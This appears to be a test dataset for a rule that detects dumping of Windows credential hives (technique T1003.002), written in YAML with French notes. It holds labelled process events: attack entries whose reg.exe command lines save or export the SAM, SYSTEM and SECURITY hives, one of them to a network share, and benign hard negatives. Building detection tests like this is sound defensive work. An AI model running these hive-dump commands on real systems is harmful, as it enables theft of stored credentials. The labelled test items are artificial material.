@@ -1,0 +1,177 @@
+- id: t1003_002_sam-test2-a1
+  split: test2
+  kind: attack
+  source: sigmahq
+  note: 'Vraie attaque : copie de la ruche SECURITY avec reg save, lancée par PsExec.'
+  file: proc_creation_win_sysinternals_psexesvc_as_system/7c0dcd3d-acf8-4f71-9570-f448b0034f94.json
+  match: save HKLM\security
+- id: t1003_002_sam-test2-a2
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Copie de SAM avec le nom de la ruche et la sortie entre guillemets.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg.exe save "HKLM\SAM" "C:\Windows\Temp\s.hiv" /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-a3
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Copie de la ruche SYSTEM dans un dossier public.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg save HKLM\SYSTEM "C:\Users\Public\Libraries\sys.hive"'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_002_sam-test2-a4
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Copie de SAM directement vers un partage réseau, nom long de la ruche.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: '"C:\Windows\system32\reg.exe" SAVE HKEY_LOCAL_MACHINE\SAM \\10.20.4.15\share$\sam.save'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-a5
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Export de la ruche SECURITY au format .reg, lancé par PsExec.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg.exe export HKLM\SECURITY C:\ProgramData\sec.reg /y'
+    ParentImage: C:\Windows\PSEXESVC.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_002_sam-test2-a6
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Sortie sans chemin, le fichier est créé dans le dossier courant.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg save hklm\sam sam.bak /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-a7
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Copie de SYSTEM lancée à distance par WinRM, en minuscules.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg save hklm\system c:\temp\system.save /y'
+    ParentImage: C:\Windows\System32\wsmprovhost.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-a8
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Version 32 bits de reg.exe lancée par un programme déposé dans Temp.'
+  event:
+    Image: C:\Windows\SysWOW64\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'C:\Windows\SysWOW64\reg.exe SAVE HKLM\SAM C:\Windows\Temp\sam.hiv'
+    ParentImage: C:\Windows\Temp\svchelper.exe
+    User: CORP\svc_sql
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-n1
+  split: test2
+  kind: hard_negative
+  source: sigmahq
+  note: 'Lecture normale de la version de Windows dans le registre.'
+  file: proc_creation_win_discovery_via_reg_queries/0022869c-49f7-4ff2-ba03-85ac42ddac58.json
+  match: CurrentBuildNumber
+- id: t1003_002_sam-test2-n2
+  split: test2
+  kind: hard_negative
+  source: sigmahq
+  note: 'Lecture normale de la langue du système dans le registre.'
+  file: proc_creation_win_reg_system_language_discovery/c43a5405-e8e1-4221-9ac9-dbe3fa14e886.json
+  match: Nls\Language
+- id: t1003_002_sam-test2-n3
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Sauvegarde d''une clé de stratégie de l''entreprise avant modification.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg export HKLM\SOFTWARE\Policies\Contoso C:\Backup\contoso_policy.reg /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-n4
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Sauvegarde des réglages de PuTTY de l''utilisateur, ruche utilisateur.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg save HKCU\Software\SimonTatham C:\Users\a.martin\Documents\putty.hiv /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1003_002_sam-test2-n5
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Export de la clé Winlogon pour garder une copie des réglages.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg export "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" C:\Temp\winlogon_backup.reg /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-n6
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Écriture d''une valeur de l''agent d''inventaire par l''outil de déploiement.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg add HKLM\SOFTWARE\Contoso\Agent /v SiteCode /t REG_SZ /d PAR01 /f'
+    ParentImage: C:\Windows\CCM\CcmExec.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_002_sam-test2-n7
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Sauvegarde planifiée de la clé d''un logiciel métier vers le disque de sauvegarde.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg save HKLM\SOFTWARE\Contoso\Inventory D:\Sauvegardes\inv.hiv /y'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
+- id: t1003_002_sam-test2-n8
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Lecture du nom de machine dans la clé Tcpip, simple diagnostic réseau.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: 'reg query HKLM\SYSTEM\CurrentControlSet\Services\Tcpip\Parameters /v Hostname'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\helpdesk01
+    IntegrityLevel: High
